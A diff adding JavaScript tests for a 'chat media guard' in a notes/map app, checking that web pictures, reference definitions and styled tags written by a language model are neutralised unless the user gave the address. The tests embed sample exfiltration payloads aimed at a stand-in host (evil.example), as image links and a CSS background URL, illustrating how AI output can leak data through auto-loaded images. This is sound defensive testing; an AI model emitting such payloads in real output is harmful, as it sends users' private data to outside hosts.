@@ -897,3 +897,96 @@ test('chat action writer: P2.1-b (iii) topic chat update_summary on a, the owner
     assert.equal(late.notes.get('a')[field], 'OWNER-EDIT', field);
   }
 });
+
+// Picture addresses in chat writes: a web picture the model wrote stays only when the program gave its address.
+const EVIL = 'https://evil.example/?q=PRIVATE';
+const ESC = '\\![';
+const WIKI = 'https://upload.wikimedia.org/wikipedia/commons/a/ab/F.jpg';
+const baseInput = { mapTitle: 'Map', outline: [], selected: [], references: [], snippets: [], files: [], history: [] };
+const given = (...urls) => new Set(urls);
+
+test('chat givenMedia: typed words and notes count, assistant turns and conversation summaries do not, and the prompt JSON is the same', () => {
+  const GIVEN = 'https://typed.example/a.png';
+  const LIVE = 'https://live.example/b.png';
+  const PLAIN = 'https://plainlink.example/c.png';
+  const input = {
+    ...baseInput,
+    outline: [{ id: 'a', title: 'A', summary: `![s](${LIVE})`, parentId: null, depth: 0 }],
+    history: [{ role: 'user', text: `see ${GIVEN}` }, { role: 'assistant', text: 'use https://assistant.example/x.png' }],
+    userTexts: [{ id: 't', parentId: null, text: 'node https://usertext.example/u.png' }],
+    summaries: [{ id: 's', parentId: 'a', members: ['a'], text: 'https://bracket.example/s.png' }],
+    files: [{ path: 'f.md', content: `[l](${PLAIN})` }]
+  };
+  const context = buildMapChatContext({ ...input, message: 'now https://message.example/m.png' });
+  const has = url => context.givenMedia?.has(url) === true;
+  assert.ok(has(GIVEN), 'a user turn');
+  assert.ok(has('https://usertext.example/u.png'), 'a text node');
+  assert.ok(has('https://message.example/m.png'), 'the current message');
+  assert.ok(has(LIVE), 'a live picture in an outline summary');
+  assert.equal(has(PLAIN), false, 'a plain link in a file');
+  assert.equal(has('https://assistant.example/x.png'), false, 'an assistant turn');
+  assert.equal(has('https://bracket.example/s.png'), false, 'a conversation summary');
+  const without = buildMapChatContext(input);
+  assert.equal(context.json, without.json, 'the message does not enter the prompt JSON');
+  assert.equal(context.json.includes('givenMedia'), false);
+  // A card's stored Prompt is note text: its bare address is not given, its live picture is.
+  const stored = buildMapChatContext({ ...baseInput, selected: [{ id: 'a', title: 'A', summary: '', detail: '', path: 'a.md', livingPrompt: `\\![x](${EVIL}) ![k](${LIVE})` }] });
+  assert.equal(stored.givenMedia.has(EVIL), false);
+  assert.equal(stored.givenMedia.has(LIVE), true);
+});
+
+for (const field of ['edit_topic_note', 'update_summary', 'add_child', 'create_md_file', 'edit_md_file']) {
+  test(`chat media guard: ${field} writes a web picture nobody gave as text; given, vault, Wikimedia and YouTube stay`, async () => {
+    const run = async (markdown, givenSet) => {
+      const w = world({ files: { 'notes/x.md': 'hello world' } });
+      const extra = givenSet ? { givenMedia: givenSet } : {};
+      const baseline = w.baseline({ mdHashes: { 'notes/x.md': contentHash('hello world') }, ...extra });
+      baseline.topicHashes.a.detailHash = contentHash('');
+      const action = {
+        edit_topic_note: { kind: 'edit_topic_note', nodeId: 'a', detail: markdown },
+        update_summary: { kind: 'update_summary', nodeId: 'a', summary: markdown },
+        add_child: { kind: 'add_child', parentId: 'a', title: 'X', summary: markdown },
+        create_md_file: { kind: 'create_md_file', path: 'notes/new.md', content: markdown },
+        edit_md_file: { kind: 'edit_md_file', path: 'notes/x.md', find: 'world', replace: markdown }
+      }[field];
+      const created = [];
+      w.ports.app().vault.create = async (path, content) => { created.push(content); };
+      const { outcome } = await apply(w, action, baseline);
+      assert.equal(outcome.status, 'done', JSON.stringify(outcome));
+      return field === 'edit_topic_note' ? w.notes.get('a').detail
+        : field === 'update_summary' ? w.notes.get('a').summary
+        : field === 'add_child' ? w.only('addNode')[0][8]
+        : field === 'create_md_file' ? created[0]
+        : w.files.get('notes/x.md').slice('hello '.length);
+    };
+    const yt = '![y](https://www.youtube.com/watch?v=dQw4w9WgXcQ)';
+    assert.equal(await run(`![x](${EVIL})`), `${ESC}x](${EVIL})`, 'no givenMedia: blocked');
+    assert.equal(await run(`![x](${EVIL})`, given()), `${ESC}x](${EVIL})`);
+    assert.equal(await run(`![x](${EVIL})`, given('https://other.example/o.png')), `${ESC}x](${EVIL})`);
+    assert.equal(await run(`![x](${EVIL})`, given(EVIL)), `![x](${EVIL})`, 'given address');
+    for (const kept of ['![v](attachments/a.png)', `![w](${WIKI})`, yt]) assert.equal(await run(kept), kept, kept);
+  });
+}
+
+test('chat media guard: edit_md_file keeps the user text around the edit byte-identical, and judges a swapped address and an insert after a !', async () => {
+  const user = ['Ref ![a][r]', '', '[r]: https://user.example/p.png', '', '<span style="color:red">hi</span>', '', '```html', '<img src="https://user.example/q.png">', '```', '', 'hello world'].join('\n');
+  const edit = async (text, find, replace, givenSet) => {
+    const w = world({ files: { 'notes/x.md': text } });
+    const baseline = w.baseline({ mdHashes: { 'notes/x.md': contentHash(text) }, ...(givenSet ? { givenMedia: givenSet } : {}) });
+    const { outcome } = await apply(w, { kind: 'edit_md_file', path: 'notes/x.md', find, replace }, baseline);
+    assert.equal(outcome.status, 'done');
+    return w.files.get('notes/x.md');
+  };
+  assert.equal(await edit(user, 'world', 'there'), user.replace('world', 'there'));
+  assert.equal(await edit(user, 'hello', 'hi'), user.replace('hello', 'hi'));
+  // The address alone swapped inside an existing picture.
+  assert.equal(await edit('![k](https://old.example/a.png)', 'https://old.example/a.png', EVIL), `${ESC}k](${EVIL})`);
+  // A picture made with the `!` the file already had.
+  assert.equal(await edit('Wow! end', ' end', `[x](${EVIL})`), `Wow${ESC}x](${EVIL})`);
+  // A picture the file already had stays when something else in it is edited.
+  assert.equal(await edit('![k](https://old.example/a.png) tail', 'tail', 'end'), '![k](https://old.example/a.png) end');
+  // A styled tag the edit adds is cut; the user's own stays.
+  assert.equal(await edit('hello', 'hello', '<span style="background:url(https://evil.example/?q=P)">x</span>'), '<​span style="background:url(https://evil.example/?q=P)">x</span>');
+  // A reference definition the edit adds for a picture the file already has is cut, so the user's own picture loads nothing new.
+  assert.equal(await edit('Ref ![a][r]\n\nend', 'end', `[r]: ${EVIL}`), `Ref ![a][r]\n\n\\[r]: ${EVIL}`);
+});
